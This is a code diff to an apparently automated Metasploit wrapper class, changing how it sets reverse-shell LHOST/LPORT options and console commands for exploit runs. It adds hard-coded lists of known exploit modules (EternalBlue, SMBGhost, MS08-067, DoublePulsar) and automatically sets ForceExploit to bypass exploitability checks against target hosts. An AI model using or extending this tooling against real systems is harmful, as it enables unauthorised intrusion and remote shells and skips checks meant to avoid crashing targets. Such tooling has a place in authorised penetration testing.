@@ -274,6 +274,32 @@ class MetasploitToolEnhanced(Tool):
             self.logger.debug(f"Could not determine local IP: {e}")
             return "127.0.0.1"
 
+    def _module_needs_lhost(self, module_path: str, payload: str) -> bool:
+        """Check if module/payload combination requires LHOST"""
+        # Reverse payloads always need LHOST
+        if "reverse" in payload.lower():
+            return True
+        # Some modules have built-in LHOST requirements
+        lhost_modules = [
+            "exploit/windows/smb/ms17_010_eternalblue",
+            "exploit/multi/handler",
+        ]
+        return any(m in module_path.lower() for m in lhost_modules)
+
+    def _module_needs_force_exploit(self, module_path: str) -> bool:
+        """Check if module needs ForceExploit to bypass check results"""
+        # Modules that often fail exploitability checks but may still work
+        force_exploit_modules = [
+            "cve_2020_0796",  # SMBGhost
+            "smbghost",
+            "ms17_010",  # EternalBlue variants
+            "eternalblue",
+            "ms08_067",  # Conficker
+            "doublepulsar",
+        ]
+        module_lower = module_path.lower()
+        return any(m in module_lower for m in force_exploit_modules)
+
     def _select_payload(
         self, module_path: str, requested_payload: str = "", target_platform: str = ""
     ) -> str:
@@ -504,34 +530,42 @@ class MetasploitToolEnhanced(Tool):
                 )
                 payload_supported = False
 
-            # ALWAYS try to set LHOST/LPORT - they're commonly needed for reverse/bind shells
-            # Don't rely on options detection which can be unreliable
-            lhost_lport_supported = True  # Assume supported
-
-            # Determine LHOST
+            # Check if LHOST/LPORT are actually supported by querying module options
+            # This prevents "Unknown datastore option" errors
+            lhost_lport_supported = False
             lhost = params.get("lhost")
-            if not lhost:
-                # Auto-detect LHOST if not provided
-                lhost = self._get_local_ip(target)
-                self.logger.info(f"Auto-detected LHOST: {lhost}")
+            lport = params.get("lport", 4444)
 
-            try:
-                exploit["LHOST"] = lhost
-                self.logger.info(f"Set LHOST to {lhost}")
-            except Exception as e:
-                self.logger.debug(f"Could not set LHOST (may not be needed): {e}")
-                lhost_lport_supported = False
+            # Only try to set LHOST/LPORT if the module actually supports them
+            # Check via module options first
+            if "LHOST" in module_options or self._module_needs_lhost(module_path, payload):
+                if not lhost:
+                    lhost = self._get_local_ip(target)
+                    self.logger.info(f"Auto-detected LHOST: {lhost}")
+                try:
+                    exploit["LHOST"] = lhost
+                    self.logger.info(f"Set LHOST to {lhost}")
+                    lhost_lport_supported = True
+                except Exception as e:
+                    self.logger.debug(f"Could not set LHOST: {e}")
+            else:
+                self.logger.debug(f"Module {module_path} does not require LHOST")
 
-            # Determine LPORT
-            lport = params.get("lport")
-            if not lport:
-                lport = 4444  # Default Metasploit port
+            if "LPORT" in module_options or (lhost_lport_supported and "reverse" in payload.lower()):
+                try:
+                    exploit["LPORT"] = lport
+                    self.logger.info(f"Set LPORT to {lport}")
+                except Exception as e:
+                    self.logger.debug(f"Could not set LPORT: {e}")
 
-            try:
-                exploit["LPORT"] = lport
-                self.logger.info(f"Set LPORT to {lport}")
-            except Exception as e:
-                self.logger.debug(f"Could not set LPORT (may not be needed): {e}")
+            # Set ForceExploit for modules that need it (bypass check results)
+            force_exploit = params.get("force_exploit", False)
+            if force_exploit or self._module_needs_force_exploit(module_path):
+                try:
+                    exploit["ForceExploit"] = True
+                    self.logger.info("Set ForceExploit to true (bypass check)")
+                except Exception as e:
+                    self.logger.debug(f"Could not set ForceExploit: {e}")
 
             # Set additional options if provided and supported
             additional_options = ["TARGETURI", "HTTPMethod", "SSL", "VHOST", "Proxies"]
@@ -554,15 +588,20 @@ class MetasploitToolEnhanced(Tool):
             exploit_command += f"set RHOSTS {target}\n"
             exploit_command += f"set RPORT {port}\n"
 
-            # ALWAYS include payload in console command - console method often works
-            # when the RPC/object method fails
+            # Include payload in console command
             exploit_command += f"set PAYLOAD {payload}\n"
             self.logger.info(f"Console command will set PAYLOAD to {payload}")
 
-            # ALWAYS include LHOST/LPORT - let Metasploit ignore if not needed
-            exploit_command += f"set LHOST {lhost}\n"
-            exploit_command += f"set LPORT {lport}\n"
-            self.logger.info(f"Console command will set LHOST={lhost}, LPORT={lport}")
+            # Only include LHOST/LPORT if supported to avoid errors
+            if lhost_lport_supported and lhost:
+                exploit_command += f"set LHOST {lhost}\n"
+                exploit_command += f"set LPORT {lport}\n"
+                self.logger.info(f"Console command will set LHOST={lhost}, LPORT={lport}")
+            
+            # Add ForceExploit if needed (bypasses exploitability checks)
+            if force_exploit or self._module_needs_force_exploit(module_path):
+                exploit_command += "set ForceExploit true\n"
+                self.logger.info("Console command will set ForceExploit=true")
 
             # Add additional options if provided
             for option in additional_options:
